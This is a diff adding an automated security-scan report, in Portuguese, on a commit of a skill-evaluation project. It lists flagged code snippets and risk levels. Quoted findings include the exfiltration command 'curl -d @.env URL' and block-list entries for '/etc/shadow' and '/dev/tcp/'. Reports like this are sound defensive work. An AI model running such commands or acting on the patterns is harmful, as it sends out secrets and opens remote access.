@@ -1,0 +1,274 @@
+[
+ {
+  "commit": "54511aaf6cc45d29ba01c19478c536e8de55355c",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "ci/bootstrap_tiers.py",
+    40,
+    "doctor_env = model_environment(dict(os.environ), 3)"
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "ci/gitlab/all-tiers.yml",
+    244,
+    "python -I -m pip --isolated install --index-url https://pypi.org/simple uv==0.13.8"
+   ],
+   [
+    "Envio de dado para fora",
+    "src/skillevaluator/tier3/eval_core/checks.py",
+    2158,
+    "name too, so <U+0060><U+0060>echo curl -d @.env URL<U+0060><U+0060> lists <U+0060><U+0060>curl -d @.env URL<U+0060><U+0060>."
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py",
+    61,
+    "\"/etc/shadow\","
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py",
+    597,
+    "\"/dev/tcp/\","
+   ],
+   [
+    "Instala pacote direto de um endereço da internet",
+    "src/skillevaluator/tier3/harbor/local_runtime.py",
+    86,
+    "\"claude-code\": \"npm install -g @anthropic-ai/claude-code  (see https://docs.claude.com/en/docs/claude-code)\","
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "ci/bootstrap_tiers.py"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "src/skillevaluator/tier3/harbor/local_runtime.py"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "src/skillevaluator/tier3/generate_dataset.py"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "ci/gitlab/all-tiers.yml"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "src/skillevaluator/evaluation/tier3_feedback_chat.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".github/workflows/ci.yml"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "src/skillevaluator/tier3/harbor/local_environment.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "CHANGELOG.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "src/skillevaluator/config/semgrep_rules.yaml"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "src/skillevaluator/plugin_component_risk.py"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    ".gitleaks.toml"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "src/skillevaluator/tier3/harbor/adapter.py"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "src/skillevaluator/plugin_component_risk.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: comentário)",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: repassa o ambiente a um processo local)",
+    "src/skillevaluator/provider_config.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "ci/feedback.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "medio",
+    "Dado pessoal (CPF ou cartão) dentro do arquivo",
+    "CHANGELOG.md"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".github/workflows/ci.yml"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "src/skillevaluator/reporting/html.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: comentário)",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: comentário)",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "ci/comment_report.py"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "src/skillevaluator/tier3/eval_core/plugin_security.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "src/skillevaluator/reporting/html.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: teste, exemplo ou documentação)",
+    "src/skillevaluator/tier3/reference_skills/api-caller/evals/evals.json"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: padrão de busca)",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "skills/skillevaluator/BENCHMARK.md"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "src/skillevaluator/_ci_onboarding_git.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "src/skillevaluator/plugin_config_risk.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "src/skillevaluator/plugin_component_risk.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: padrão de busca)",
+    "src/skillevaluator/tier3/eval_core/checks.py"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/evaluate-all-tiers.yml"
+   ]
+  ],
+  "cobertura": [
+   734,
+   1571
+  ],
+  "fora": {
+   "testes": [
+    759,
+    [
+     "tests/fixtures/plugins/bundled-script-hooks/.claude-plugin/plugin.json",
+     "tests/fixtures/skills/lookup-code/SKILL.md",
+     "tests/fixtures/skillspector-2.13.3-reference-caveat/SKILL.md"
+    ]
+   ],
+   "documentação": [
+    75,
+    [
+     "docs/AGENTS.md",
+     "docs/superpowers/specs/2026-11-16-requirement-ledger-tier2.md",
+     "docs/assets/get-started-cli.svg"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    3,
+    [
+     "src/skillevaluator/tier3/reference_skills/create-custom-grader/evals/files/create-custom-grader-002/csv-summary/evals/files/sales.csv",
+     "fern/package-lock.json",
+     "uv.lock"
+    ]
+   ]
+  }
+ }
+]
